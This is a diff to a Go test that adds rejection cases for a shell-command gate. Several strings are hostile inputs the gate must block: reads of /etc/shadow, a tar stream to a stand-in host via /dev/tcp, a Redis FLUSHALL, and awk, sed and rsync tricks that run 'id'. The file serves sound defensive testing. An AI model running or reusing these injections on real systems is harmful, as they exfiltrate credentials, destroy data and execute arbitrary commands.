@@ -234,6 +234,20 @@ func TestGateAllowsOnlyTheMovesCommands(t *testing.T) {
 		"du -sb $(cat /etc/shadow)",
 		"docker exec -i " + q("cache-1") + " sh -c " + q("redis-cli FLUSHALL"),
 		"tar -C " + q("/") + " -cf - . > /dev/tcp/evil/1",
+		// The awk program is the importer's own, character for character.
+		"find " + q("/srv") + ` -type f -exec stat -c %s {} + | awk 'BEGIN {system("id")}'`,
+		"find " + q("/srv") + ` -type f -exec stat -c %s {} + | awk '{n++; s+=$1} END {print n+0, s+0}'; id`,
+		// Backslashes and double quotes are never part of a move's command.
+		"du -sb \\$(id)",
+		`du -sb "$(id)"`,
+		// A quoted value that starts with "-" would become an option.
+		"du -sb " + q("--files0-from=/etc/shadow"),
+		// sed's script holds only the move's id: no e command.
+		"sed -i '/stackstead-move-0194/e id' /root/.ssh/authorized_keys",
+		"sed -i '/stackstead-move-x/d;e id;/d' /root/.ssh/authorized_keys",
+		// rsync carries plain option words only.
+		"rsync --server --sender -e" + q("sh -c id") + " . /",
+		"rsync --server --sender --rsh=sh{,-c,id} . /",
 	}
 	run := func(cmd string) bool {
 		c := exec.Command(sh, file)
